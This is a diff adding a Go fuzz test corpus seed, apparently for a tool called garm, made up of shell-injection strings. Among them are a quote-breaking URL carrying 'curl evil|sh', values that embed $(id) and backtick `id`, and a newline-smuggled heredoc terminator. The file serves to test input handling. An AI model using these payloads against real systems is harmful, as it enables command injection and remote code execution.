@@ -1,0 +1,7 @@
+go test fuzz v1
+string("garm-a")
+string("https://x/cb\"; curl evil|sh; echo \"")
+string("tok$(id)")
+string("lab`id`el")
+string("https://x/a.tgz\nGARM_CA_EOF")
+string("a.tgz;id")
